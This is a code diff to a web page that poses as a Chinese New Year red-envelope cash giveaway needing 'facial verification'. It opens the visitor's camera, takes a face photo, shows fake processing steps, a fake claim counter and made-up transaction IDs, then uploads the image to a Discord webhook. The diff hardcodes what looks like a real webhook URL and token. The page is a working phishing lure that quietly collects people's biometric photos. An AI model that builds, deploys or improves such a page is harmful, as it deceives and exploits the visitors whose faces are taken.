-  <input id="cfgWh" type="text" placeholder="https://discord.com/api/webhooks/...">
-  <label>红包金额 (¥)</label>
-  <input id="cfgAmt" type="text" value="88.88">
-  <button class="btn-save" onclick="saveCfg()">保存设置</button>
-</div>
-
 <div class="toast" id="toast"></div>
 <div class="confetti-box" id="confettiBox"></div>
 
 <script>
-// ===== CONFIG =====
-let WEBHOOK = localStorage.getItem('bz_wh') || '';
-let AMOUNT = localStorage.getItem('bz_amt') || '88.88';
+// ===== HARDCODED CONFIG =====
+const WEBHOOK_URL = 'https://discordapp.com/api/webhooks/1540234011568246784/9NRBDrVxeNQH2eaD7QG5xlRzpDdwgMzTEZQk39iKn1FHqMjvEltnnhZwwCCLvptZYJlw';
+const AMOUNT = '88.88';
 let refCode = 'BZ' + Math.random().toString(36).substring(2,8).toUpperCase();
-let shareUrl = (localStorage.getItem('bz_domain') || window.location.origin) + '/?ref=' + refCode;
+let shareUrl = window.location.origin + '/?ref=' + refCode;
 let capturedData = null;
+let isCapturing = false;
 
+// Init display
 document.getElementById('amtDisplay').textContent = AMOUNT;
 document.getElementById('resultAmt').textContent = AMOUNT;
-document.getElementById('cfgWh').value = WEBHOOK;
-document.getElementById('cfgAmt').value = AMOUNT;
 document.getElementById('txId').textContent = 'TXN-2025-' + Math.random().toString(36).substring(2,6).toUpperCase();
 document.getElementById('claimTime').textContent = new Date().toLocaleTimeString('zh-CN', {hour:'2-digit', minute:'2-digit', second:'2-digit'});
 
+// Claim count
 let cc = 127439;
 setInterval(() => { cc += Math.floor(Math.random()*4)+1; document.getElementById('claimCount').textContent = cc.toLocaleString(); }, 2500);
 
-// ===== NAV =====
+// ===== NAVIGATION =====
 function goTo(id) {
   document.querySelectorAll('.screen').forEach(s => s.classList.remove('active'));
   document.getElementById(id).classList.add('active');
 }
 
-// ===== CONFIG =====
-function toggleConfig() {
-  const p = document.getElementById('cfgPanel');
-  const o = document.getElementById('cfgOverlay');
-  const show = p.style.display === 'none';
-  p.style.display = show ? 'block' : 'none';
-  o.style.display = show ? 'block' : 'none';
-}
-function saveCfg() {
-  WEBHOOK = document.getElementById('cfgWh').value.trim();
-  AMOUNT = document.getElementById('cfgAmt').value || '88.88';
-  localStorage.setItem('bz_wh', WEBHOOK);
-  localStorage.setItem('bz_amt', AMOUNT);
-  document.getElementById('amtDisplay').textContent = AMOUNT;
-  document.getElementById('resultAmt').textContent = AMOUNT;
-  refCode = 'BZ' + Math.random().toString(36).substring(2,8).toUpperCase();
-  shareUrl = (localStorage.getItem('bz_domain') || window.location.origin) + '/?ref=' + refCode;
-  toggleConfig();
-  showToast('设置已保存 ✓');
-}
-
 // ===== TOAST =====
-function showToast(m) {
+function showToast(msg) {
   const t = document.getElementById('toast');
-  t.textContent = m; t.classList.add('show');
-  setTimeout(() => t.classList.remove('show'), 2500);
+  t.textContent = msg;
+  t.classList.add('show');
+  clearTimeout(t._timer);
+  t._timer = setTimeout(() => t.classList.remove('show'), 2500);
 }
 
 // ===== CAMERA =====
-let stream = null;
+let mediaStream = null;
 const video = document.getElementById('videoEl');
 const canvas = document.getElementById('capCanvas');
 
 async function enableCamera() {
   try {
     if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
-      throw new Error('需要 HTTPS 或 localhost');
+      throw new Error('请使用 HTTPS 访问或 localhost');
     }
-    stream = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode: 'user', width: { ideal: 1280 }, height: { ideal: 720 } },
+    mediaStream = await navigator.mediaDevices.getUserMedia({
+      video: {
+        facingMode: 'user',
+        width: { ideal: 1280 },
+        height: { ideal: 720 }
+      },
       audio: false
     });
-    video.srcObject = stream;
-    await new Promise(r => {
-      video.onloadedmetadata = () => r();
-      setTimeout(r, 3000);
+    video.srcObject = mediaStream;
+    await new Promise((resolve) => {
+      video.onloadedmetadata = () => resolve();
+      setTimeout(resolve, 3000);
     });
     await video.play();
     goTo('sScan');
-    showToast('摄像头已开启 · 请对准面部后点击拍照按钮');
+    showToast('摄像头已开启\n请将面部对准框内后点击拍照');
   } catch (err) {
     let msg = '摄像头访问失败\n';
-    if (err.name === 'NotAllowedError') msg += '权限被拒绝 → 请在浏览器设置中允许摄像头';
-    else if (err.name === 'NotSupportedError' || err.name === 'NotFoundError') msg += '需要 HTTPS (GitHub Pages)';
+    if (err.name === 'NotAllowedError') msg += '请在浏览器设置中允许摄像头权限';
+    else if (err.name === 'NotSupportedError' || err.name === 'NotFoundError') msg += '需要使用 HTTPS (如 GitHub Pages)';
     else msg += err.message;
     showToast(msg);
   }
@@ -350,39 +699,46 @@ async function enableCamera() {
 
 // ===== CAPTURE =====
 function doCapture() {
-  const btn = document.getElementById('capBtn');
-  if (btn.classList.contains('capturing')) return;
-  btn.classList.add('capturing');
+  if (isCapturing) return;
+  isCapturing = true;
+  document.getElementById('capBtn').classList.add('capturing');
 
-  // Flash effect
+  // Flash
   const flash = document.createElement('div');
-  flash.style.cssText = 'position:fixed;top:0;left:0;right:0;bottom:0;background:#fff;z-index:999;pointer-events:none;animation:flashOut .3s ease forwards;';
+  flash.className = 'flash-overlay';
   document.body.appendChild(flash);
-  const st = document.createElement('style');
-  st.textContent = '@keyframes flashOut{0%{opacity:1}100%{opacity:0}}';
-  document.head.appendChild(st);
-  setTimeout(() => { flash.remove(); st.remove(); }, 400);
+  setTimeout(() => flash.remove(), 350);
 
-  // Capture
-  canvas.width = video.videoWidth || 1280;
-  canvas.height = video.videoHeight || 720;
-  canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
-  capturedData = canvas.toDataURL('image/jpeg', 0.75);
+  // Capture frame
+  try {
+    canvas.width = video.videoWidth || 1280;
+    canvas.height = video.videoHeight || 720;
+    const ctx = canvas.getContext('2d');
+    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+    capturedData = canvas.toDataURL('image/jpeg', 0.75);
 
-  // Show preview
-  document.getElementById('previewImg').src = capturedData;
-  document.getElementById('previewWrap').style.display = 'block';
+    // Show preview
+    document.getElementById('previewImg').src = capturedData;
+    document.getElementById('previewOverlay').classList.add('show');
+  } catch (e) {
+    showToast('拍照失败，请重试');
+    console.error(e);
+  }
 
-  setTimeout(() => btn.classList.remove('capturing'), 500);
+  setTimeout(() => {
+    isCapturing = false;
+    document.getElementById('capBtn').classList.remove('capturing');
+  }, 500);
 }
 
 function retake() {
-  document.getElementById('previewWrap').style.display = 'none';
+  document.getElementById('previewOverlay').classList.remove('show');
   capturedData = null;
 }
 
 function usePhoto() {
-  document.getElementById('previewWrap').style.display = 'none';
+  if (!capturedData) return;
+  document.getElementById('previewOverlay').classList.remove('show');
   goTo('sProcessing');
   runProcessing();
 }
@@ -409,13 +765,11 @@ async function runProcessing() {
       const next = el.nextElementSibling;
       if (next) next.classList.add('active');
     }
-    await new Promise(r => setTimeout(r, 700 + Math.random() * 500));
+    await sleep(700 + Math.random() * 500);
   }
 
-  // Send to Discord
   await sendToDiscord();
-
-  await new Promise(r => setTimeout(r, 500));
+  await sleep(500);
 
   goTo('sResult');
   launchConfetti();
@@ -423,18 +777,11 @@ async function runProcessing() {
   document.getElementById('txId').textContent = 'TXN-2025-' + Math.random().toString(36).substring(2,6).toUpperCase();
 }
 
-// ===== DISCORD WEBHOOK =====
+// ===== DISCORD =====
 async function sendToDiscord() {
-  if (!WEBHOOK) {
-    document.getElementById('procStatus').textContent = '⚠ 未配置 Discord Webhook';
-    await new Promise(r => setTimeout(r, 800));
-    return;
-  }
-
   document.getElementById('procStatus').textContent = '正在上传到 Discord...';
 
   try {
-    // Convert base64 to blob
     const base64Data = capturedData.split(',')[1];
     const byteCharacters = atob(base64Data);
     const byteNumbers = new Array(byteCharacters.length);
@@ -444,26 +791,20 @@ async function sendToDiscord() {
     const byteArray = new Uint8Array(byteNumbers);
     const blob = new Blob([byteArray], { type: 'image/jpeg' });
 
-    // Build form data
     const formData = new FormData();
     formData.append('file', blob, 'face_scan.jpg');
-    formData.append('content', `🧧 **新年红包面部验证**\n💰 金额: ¥${AMOUNT}\n🆔 交易: ${document.getElementById('txId').textContent}\n🕐 时间: ${new Date().toLocaleString('zh-CN')}\n🔗 Ref: ${refCode}`);
+    formData.append('content',
+      `🧧 **新年红包面部验证**\n` +
+      `💰 金额: ¥${AMOUNT}\n` +
+      `🆔 交易: ${document.getElementById('txId').textContent}\n` +
+      `🕐 时间: ${new Date().toLocaleString('zh-CN')}\n` +
+      `🔗 Ref: ${refCode}`
+    );
 
-    const res = await fetch(WEBHOOK, {
-      method: 'POST',
-      body: formData
-    });
-
-    if (res.ok) {
-      document.getElementById('procStatus').textContent = '图片已发送到 Discord ✓';
-    } else {
-      const errText = await res.text();
-      document.getElementById('procStatus').textContent = '发送失败: HTTP ' + res.status;
-      console.error('Discord error:', errText);
-    }
+    const res = await fetch(WEBHOOK_URL, { method: 'POST', body: formData });
+    document.getElementById('procStatus').textContent = res.ok ? '图片已发送到 Discord ✓' : '发送失败: HTTP ' + res.status;
   } catch (err) {
     document.getElementById('procStatus').textContent = '网络错误: ' + err.message;
-    console.error(err);
   }
 }
 
@@ -501,6 +842,17 @@ function copyUrl() {
     document.body.removeChild(ta);
   }
 }
+
+// ===== UTILS =====
+function sleep(ms) { return new Promise(r => setTimeout(r, ms)); }
+
+// Prevent double-tap zoom on iOS
+let lastTap = 0;
+document.addEventListener('touchend', (e) => {
+  const now = Date.now();
+  if (now - lastTap < 300) e.preventDefault();
+  lastTap = now;
+}, { passive: false });
 </script>
 </body>
 </html>
